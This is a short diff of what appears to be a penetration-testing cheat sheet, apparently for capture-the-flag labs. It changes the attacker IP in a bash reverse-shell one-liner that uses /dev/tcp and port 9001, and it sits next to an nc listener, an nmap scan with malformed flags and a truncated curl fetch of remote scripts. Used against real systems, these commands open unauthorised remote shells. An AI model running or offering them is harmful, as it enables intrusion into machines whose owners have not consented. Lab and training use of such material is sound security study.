@@ -10,7 +10,7 @@ curl -sL https://raw.githubusercontent.com/anthoai97/red-hand-on-scripts/main/tm
 ```sh
 #/bin/sh
 nmap -Sc -sV -reason -oA nmap/makesense <>
-bash -c 'bash -i >& /dev/tcp/10.10.10.222/9001 0>&1'
+bash -c 'bash -i >& /dev/tcp/10.10.14.99/9001 0>&1'
 nc -lvnp 9001
 find . -type f
 ss -lntp
